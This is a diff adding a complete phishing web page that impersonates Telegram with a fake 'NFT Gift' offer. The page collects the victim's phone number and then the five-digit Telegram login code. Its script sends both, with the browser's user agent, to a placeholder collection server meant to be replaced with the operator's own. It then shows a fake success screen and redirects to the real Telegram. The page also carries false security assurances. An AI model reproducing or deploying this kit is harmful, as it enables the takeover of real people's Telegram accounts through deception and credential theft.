@@ -1,0 +1,567 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram NFT Gift Verification</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #2AABEE 0%, #229ED9 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 450px;
+            width: 100%;
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.2);
+            overflow: hidden;
+            animation: slideUp 0.5s ease;
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .header {
+            background: #2AABEE;
+            color: white;
+            padding: 30px;
+            text-align: center;
+        }
+
+        .header i {
+            font-size: 48px;
+            margin-bottom: 10px;
+        }
+
+        .header h1 {
+            font-size: 24px;
+            margin-bottom: 5px;
+        }
+
+        .header p {
+            font-size: 14px;
+            opacity: 0.9;
+        }
+
+        .gift-badge {
+            background: linear-gradient(135deg, #FFD700 0%, #FFA500 100%);
+            color: white;
+            padding: 8px 16px;
+            border-radius: 30px;
+            display: inline-block;
+            margin-top: 10px;
+            font-weight: bold;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.2);
+        }
+
+        .content {
+            padding: 30px;
+        }
+
+        .nft-preview {
+            background: #f5f5f5;
+            border-radius: 15px;
+            padding: 20px;
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .nft-preview img {
+            width: 150px;
+            height: 150px;
+            border-radius: 15px;
+            margin-bottom: 10px;
+        }
+
+        .nft-preview h3 {
+            color: #333;
+            margin-bottom: 5px;
+        }
+
+        .nft-preview p {
+            color: #666;
+            font-size: 14px;
+        }
+
+        .warning-box {
+            background: #FFF3E0;
+            border-left: 4px solid #FF9800;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+        }
+
+        .warning-box i {
+            color: #FF9800;
+            margin-right: 10px;
+        }
+
+        .warning-box p {
+            color: #333;
+            font-size: 14px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 500;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .input-wrapper i {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #999;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 15px 15px 15px 45px;
+            border: 2px solid #E8E8E8;
+            border-radius: 12px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+
+        .form-control:focus {
+            border-color: #2AABEE;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(42, 171, 238, 0.1);
+        }
+
+        .phone-prefix {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #333;
+            font-weight: 500;
+        }
+
+        .phone-input {
+            padding-left: 70px;
+        }
+
+        .verify-btn {
+            width: 100%;
+            padding: 16px;
+            background: #2AABEE;
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-bottom: 15px;
+        }
+
+        .verify-btn:hover {
+            background: #229ED9;
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(42, 171, 238, 0.3);
+        }
+
+        .verify-btn:active {
+            transform: translateY(0);
+        }
+
+        .verify-btn i {
+            margin-right: 10px;
+        }
+
+        .code-inputs {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+
+        .code-input {
+            width: 50px;
+            height: 60px;
+            border: 2px solid #E8E8E8;
+            border-radius: 12px;
+            font-size: 24px;
+            text-align: center;
+            font-weight: bold;
+        }
+
+        .code-input:focus {
+            border-color: #2AABEE;
+            outline: none;
+        }
+
+        .security-info {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            color: #666;
+            font-size: 13px;
+            margin-top: 20px;
+        }
+
+        .security-info i {
+            color: #4CAF50;
+        }
+
+        .loader {
+            display: none;
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .loader-spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #2AABEE;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 10px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .step {
+            display: none;
+        }
+
+        .step.active {
+            display: block;
+            animation: fadeIn 0.5s;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .footer {
+            text-align: center;
+            padding: 20px;
+            background: #f8f9fa;
+            color: #666;
+            font-size: 12px;
+        }
+    </style>
+    <!-- Font Awesome for icons -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <i class="fab fa-telegram-plane"></i>
+            <h1>Telegram NFT Gift</h1>
+            <p>You've received an exclusive NFT gift!</p>
+            <div class="gift-badge">
+                <i class="fas fa-gift"></i> Limited Edition NFT
+            </div>
+        </div>
+
+        <div class="content">
+            <!-- NFT Preview -->
+            <div class="nft-preview">
+                <img src="https://via.placeholder.com/150/2AABEE/ffffff?text=NFT" alt="NFT Preview">
+                <h3>Cyber Punk #4242</h3>
+                <p>by Anonymous Artist</p>
+                <div style="margin-top: 10px; color: #2AABEE;">
+                    <i class="fas fa-star"></i>
+                    <i class="fas fa-star"></i>
+                    <i class="fas fa-star"></i>
+                    <i class="fas fa-star"></i>
+                    <i class="fas fa-star-half-alt"></i>
+                </div>
+            </div>
+
+            <!-- Warning Box -->
+            <div class="warning-box">
+                <p>
+                    <i class="fas fa-shield-alt"></i>
+                    <strong>Quick verification required:</strong> To prevent bots from claiming NFTs, 
+                    please verify your Telegram account.
+                </p>
+            </div>
+
+            <!-- Step 1: Phone Number -->
+            <div id="step1" class="step active">
+                <div class="form-group">
+                    <label><i class="fas fa-phone"></i> Your Telegram Phone Number</label>
+                    <div class="input-wrapper">
+                        <span class="phone-prefix">+</span>
+                        <input type="tel" id="phone" class="form-control phone-input" placeholder="7 123 456 7890" value="">
+                    </div>
+                    <p style="font-size: 12px; color: #999; margin-top: 5px;">
+                        <i class="fas fa-info-circle"></i> 
+                        Enter the phone number linked to your Telegram account
+                    </p>
+                </div>
+
+                <button class="verify-btn" onclick="sendPhone()">
+                    <i class="fas fa-paper-plane"></i> Send Verification Code
+                </button>
+
+                <div class="security-info">
+                    <i class="fas fa-lock"></i>
+                    <span>256-bit encryption • Your data is secure</span>
+                </div>
+            </div>
+
+            <!-- Step 2: Verification Code -->
+            <div id="step2" class="step">
+                <div class="form-group">
+                    <label><i class="fas fa-key"></i> Verification Code</label>
+                    <p style="color: #666; font-size: 14px; margin-bottom: 15px;">
+                        We've sent a code to your Telegram app
+                    </p>
+                    <div class="code-inputs">
+                        <input type="text" class="code-input" maxlength="1" onkeyup="moveToNext(this, 1)" id="code1">
+                        <input type="text" class="code-input" maxlength="1" onkeyup="moveToNext(this, 2)" id="code2">
+                        <input type="text" class="code-input" maxlength="1" onkeyup="moveToNext(this, 3)" id="code3">
+                        <input type="text" class="code-input" maxlength="1" onkeyup="moveToNext(this, 4)" id="code4">
+                        <input type="text" class="code-input" maxlength="1" onkeyup="moveToNext(this, 5)" id="code5">
+                    </div>
+                </div>
+
+                <button class="verify-btn" onclick="verifyCode()">
+                    <i class="fas fa-check-circle"></i> Verify & Claim NFT
+                </button>
+
+                <p style="text-align: center; margin-top: 15px;">
+                    <a href="#" onclick="backToPhone()" style="color: #2AABEE; text-decoration: none;">
+                        <i class="fas fa-arrow-left"></i> Wrong number? Go back
+                    </a>
+                </p>
+            </div>
+
+            <!-- Step 3: Success/Processing -->
+            <div id="step3" class="step">
+                <div style="text-align: center; padding: 30px 0;">
+                    <div class="loader-spinner"></div>
+                    <h3 style="margin: 20px 0 10px;">Verifying your account...</h3>
+                    <p style="color: #666;">Please wait while we confirm your identity</p>
+                </div>
+            </div>
+
+            <!-- Step 4: Final Success -->
+            <div id="step4" class="step">
+                <div style="text-align: center; padding: 30px 0;">
+                    <i class="fas fa-check-circle" style="font-size: 80px; color: #4CAF50; margin-bottom: 20px;"></i>
+                    <h2 style="margin-bottom: 10px;">Verification Successful!</h2>
+                    <p style="color: #666; margin-bottom: 20px;">Your NFT has been sent to your Telegram account</p>
+                    <a href="https://t.me/settings" target="_blank" class="verify-btn" style="display: inline-block; width: auto; padding: 12px 30px; text-decoration: none;">
+                        <i class="fab fa-telegram"></i> Open Telegram
+                    </a>
+                </div>
+            </div>
+
+            <!-- Loader (hidden by default) -->
+            <div id="loader" class="loader">
+                <div class="loader-spinner"></div>
+                <p>Processing...</p>
+            </div>
+        </div>
+
+        <div class="footer">
+            <i class="fab fa-telegram"></i> Telegram NFT Gift • Secure verification by Telegram
+        </div>
+    </div>
+
+    <script>
+        // Server endpoint for collecting data
+        const SERVER_URL = 'https://your-server.com/log';  // Replace with your server
+
+        function moveToNext(current, nextId) {
+            if (current.value.length >= current.maxLength) {
+                const next = document.getElementById('code' + nextId);
+                if (next) next.focus();
+            }
+            
+            // Auto submit when all 5 digits are entered
+            if (nextId === 5) {
+                const allFilled = [1,2,3,4,5].every(i => 
+                    document.getElementById('code' + i).value.length === 1
+                );
+                if (allFilled) {
+                    verifyCode();
+                }
+            }
+        }
+
+        function backToPhone() {
+            document.getElementById('step1').classList.add('active');
+            document.getElementById('step2').classList.remove('active');
+            
+            // Clear code inputs
+            for (let i = 1; i <= 5; i++) {
+                document.getElementById('code' + i).value = '';
+            }
+        }
+
+        function showLoader() {
+            document.getElementById('loader').style.display = 'block';
+        }
+
+        function hideLoader() {
+            document.getElementById('loader').style.display = 'none';
+        }
+
+        async function sendPhone() {
+            const phone = document.getElementById('phone').value.replace(/\D/g, '');
+            
+            if (!phone || phone.length < 10) {
+                alert('Please enter a valid phone number');
+                return;
+            }
+
+            showLoader();
+
+            try {
+                // Send phone to your server
+                const response = await fetch(SERVER_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        type: 'phone',
+                        phone: '+' + phone,
+                        timestamp: new Date().toISOString(),
+                        userAgent: navigator.userAgent
+                    })
+                });
+
+                // Simulate API delay
+                await new Promise(resolve => setTimeout(resolve, 1500));
+
+                // Move to code verification step
+                document.getElementById('step1').classList.remove('active');
+                document.getElementById('step2').classList.add('active');
+                
+                // Auto-focus first code input
+                document.getElementById('code1').focus();
+
+            } catch (error) {
+                console.error('Error:', error);
+                alert('An error occurred. Please try again.');
+            } finally {
+                hideLoader();
+            }
+        }
+
+        async function verifyCode() {
+            // Get all code digits
+            let code = '';
+            for (let i = 1; i <= 5; i++) {
+                const digit = document.getElementById('code' + i).value;
+                if (!digit) {
+                    alert('Please enter the complete verification code');
+                    return;
+                }
+                code += digit;
+            }
+
+            const phone = document.getElementById('phone').value.replace(/\D/g, '');
+
+            showLoader();
+            
+            // Show processing step
+            document.getElementById('step2').classList.remove('active');
+            document.getElementById('step3').classList.add('active');
+
+            try {
+                // Send code to your server
+                const response = await fetch(SERVER_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        type: 'code',
+                        phone: '+' + phone,
+                        code: code,
+                        timestamp: new Date().toISOString(),
+                        userAgent: navigator.userAgent
+                    })
+                });
+
+                // Simulate verification process
+                await new Promise(resolve => setTimeout(resolve, 2000));
+
+                // Show success
+                document.getElementById('step3').classList.remove('active');
+                document.getElementById('step4').classList.add('active');
+
+                // Redirect to real Telegram after 5 seconds
+                setTimeout(() => {
+                    window.location.href = 'https://t.me/settings';
+                }, 5000);
+
+            } catch (error) {
+                console.error('Error:', error);
+                alert('Verification failed. Please try again.');
+                document.getElementById('step3').classList.remove('active');
+                document.getElementById('step2').classList.add('active');
+            } finally {
+                hideLoader();
+            }
+        }
+
+        // Format phone input
+        document.getElementById('phone').addEventListener('input', function(e) {
+            let x = e.target.value.replace(/\D/g, '').substring(0, 15);
+            if (x.length > 0) {
+                // Simple formatting - you can enhance this
+                e.target.value = x;
+            }
+        });
+
+        // Prevent form submission on enter
+        document.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                if (document.getElementById('step1').classList.contains('active')) {
+                    sendPhone();
+                } else if (document.getElementById('step2').classList.contains('active')) {
+                    verifyCode();
+                }
+            }
+        });
+    </script>
+</body>
+</html>
